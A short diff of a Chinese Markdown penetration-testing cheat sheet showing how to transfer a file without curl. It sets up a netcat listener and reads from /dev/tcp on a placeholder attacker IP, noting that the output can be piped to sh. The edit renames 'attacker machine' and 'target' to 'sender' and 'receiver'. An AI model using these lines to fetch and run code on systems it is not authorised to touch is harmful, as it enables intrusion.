@@ -107,13 +107,13 @@ sudo python3 -m http.server port
 
 ### 无curl命令传文件(利用伪设备)
 
-攻击机执行：
+发送端执行：
 
 ```shell
 nc -lvnp port < file.sh
 ```
 
-靶机执行：
+接收端执行：
 
 ```shell
 cat < /dev/tcp/attacker_ip/port # 后可拼接重定向/sh命令
